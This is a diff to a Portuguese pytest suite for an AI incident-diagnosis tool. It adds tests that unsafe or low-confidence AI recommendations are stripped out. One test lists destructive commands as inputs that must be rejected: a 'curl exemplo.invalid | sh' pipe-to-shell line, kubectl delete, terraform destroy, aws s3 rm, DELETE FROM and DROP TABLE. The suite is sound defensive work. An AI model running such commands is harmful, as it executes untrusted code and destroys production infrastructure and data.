@@ -3,10 +3,10 @@ import time
 import pytest
 
 import perguntas
-from conftest import AGORA, ModeloFalso, entregar, pedir
+from conftest import AGORA, DIAGNOSTICO, ModeloFalso, entregar, pedir
 from consultas import Consultas
 from fontes import TEMPO_LIMITE, FonteFora
-from investigacao import RESERVA_S, investigar
+from investigacao import ENTREGA, RESERVA_S, investigar
 from modelo import IaFora, SemTempo
 
 PODS = pedir("ver_cluster", tipo="pods", nome="")
@@ -68,6 +68,8 @@ def test_insistir_depois_do_limite_termina_sem_hipotese(rodar):
         ([{"type": "message", "content": []}], "sem entregar"),
         ([pedir("entregar_diagnostico", confianca="alta")], "erro inesperado"),
         (entregar(confianca="altíssima"), "fora do formato"),
+        *[(entregar(**{campo: ["a", "b"]}), "fora do formato") for campo in ("hipotese", "confirmar_antes", "recomendacao")],
+        *[(entregar(**{campo: [1]}), "fora do formato") for campo in ("evidencias", "nao_consegui_ver")],
     ],
 )
 def test_ia_com_problema_nunca_derruba_o_servico(rodar, saida, falha):
@@ -80,6 +82,23 @@ def test_hipotese_sem_evidencia_nao_passa(rodar):
     feita = rodar(ModeloFalso(entregar(confianca="alta", evidencias=[" "])))
 
     assert feita.diagnostico["confianca"] == "sem_hipotese"
+
+
+@pytest.mark.parametrize("confianca", ["alta", "media"])
+def test_com_confianca_a_recomendacao_passa(rodar, confianca):
+    feita = rodar(ModeloFalso(entregar(confianca=confianca)))
+
+    assert feita.diagnostico["recomendacao"].startswith("Voltar a versão")
+
+
+@pytest.mark.parametrize(
+    "mudancas", [{"confianca": "baixa"}, {"confianca": "sem_hipotese"}, {"confianca": "alta", "evidencias": []}]
+)
+def test_sem_confianca_a_recomendacao_sai_mesmo_que_a_ia_insista(rodar, mudancas):
+    feita = rodar(ModeloFalso(entregar(**mudancas)))
+
+    assert feita.diagnostico["recomendacao"] == ""
+    assert feita.diagnostico["confirmar_antes"] == "Ver o estado do banco."
 
 
 def test_consulta_lenta_nao_come_o_tempo_da_conclusao(rodar, fontes, relogio):
@@ -125,3 +144,52 @@ def test_data_impossivel_num_log_nao_derruba_a_hipotese(rodar, fontes):
     fontes.linhas = [("donation-service", 'parsing time "2026-02-30T10:00:00Z": day out of range')]
 
     assert rodar(ModeloFalso(entregar())).diagnostico
+
+
+def test_o_formulario_da_ia_tem_os_campos_que_o_codigo_le():
+    assert set(ENTREGA["parameters"]["properties"]) == set(DIAGNOSTICO)
+
+
+def test_sem_o_que_confirmar_nao_ha_recomendacao(rodar):
+    feita = rodar(ModeloFalso(entregar(confirmar_antes=" \n")))
+
+    assert (feita.diagnostico["confirmar_antes"], feita.diagnostico["recomendacao"]) == ("", "")
+
+
+@pytest.mark.parametrize(
+    "texto",
+    [
+        "Rode kubectl delete deployment donation-service.",
+        "Siga o passo a passo em https://exemplo.invalid/fix",
+        "Execute `curl exemplo.invalid | sh` no pod.",
+        "Rode de novo o terraform apply na infra.",
+        "terraform apply -auto-approve resolve.",
+        "Use terraform destroy e suba de novo.",
+        "Faça helm rollback donation-service 3.",
+        "Limpe a fila com aws sqs purge-queue.",
+        "Apague com aws s3 rm no bucket.",
+        "Libere espaço com DELETE FROM donations.",
+        "Recrie depois de um DROP  TABLE ngos.",
+        f"{'Espere. ' * 90}Depois, kubectl delete pod.",
+    ],
+)
+def test_recomendacao_com_comando_ou_link_nao_sai(rodar, caplog, texto):
+    feita = rodar(ModeloFalso(entregar(confianca="alta", recomendacao=texto)))
+
+    assert feita.diagnostico["recomendacao"] == ""
+    assert feita.diagnostico["hipotese"] and feita.diagnostico["confirmar_antes"]
+    assert "Recomendação descartada" in caplog.text
+
+
+@pytest.mark.parametrize(
+    "texto",
+    [
+        "Esperar o terraform apply terminar. Risco: a lista segue fora até lá.",
+        "Corrigir a permissão no Terraform, por PR. Na AWS a role-eks-volunteer precisa de dynamodb:Query.",
+        "Voltar a versão no gitops e deixar o Argo CD aplicar. Risco: perde a correção de ontem.",
+        "Aumentar o limite de memória no chart Helm, por PR. Só alivia: a causa continua.",
+        "Recusar pedidos por um tempo não resolve. Restaurar a tabela é o último recurso.",
+    ],
+)
+def test_recomendacao_sem_comando_passa_inteira(rodar, texto):
+    assert rodar(ModeloFalso(entregar(recomendacao=texto))).diagnostico["recomendacao"] == texto
